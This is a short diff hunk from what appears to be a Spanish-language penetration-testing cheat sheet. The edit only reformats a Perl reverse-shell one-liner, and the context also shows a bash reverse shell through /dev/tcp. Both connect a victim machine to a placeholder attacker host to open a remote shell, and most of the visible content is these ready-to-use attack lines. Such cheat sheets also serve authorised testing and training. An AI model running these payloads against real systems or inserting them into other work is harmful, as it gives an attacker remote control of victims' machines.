@@ -42,7 +42,7 @@ Maquina victima
 
 `bash -i >& /dev/tcp/attackerip/8080 0>&1`
 
-`perl -MIO -e '$p=fork;exit,if($p);$c=new IO::Socket::INET(PeerAddr,"attackerip:443");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;'`
+	perl -MIO -e '$p=fork;exit,if($p);$c=new IO::Socket::INET(PeerAddr,"attackerip:443");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;'
 
 # [ tips and tricks ](https://jivoi.github.io/2015/07/01/pentest-tips-and-tricks/)
 
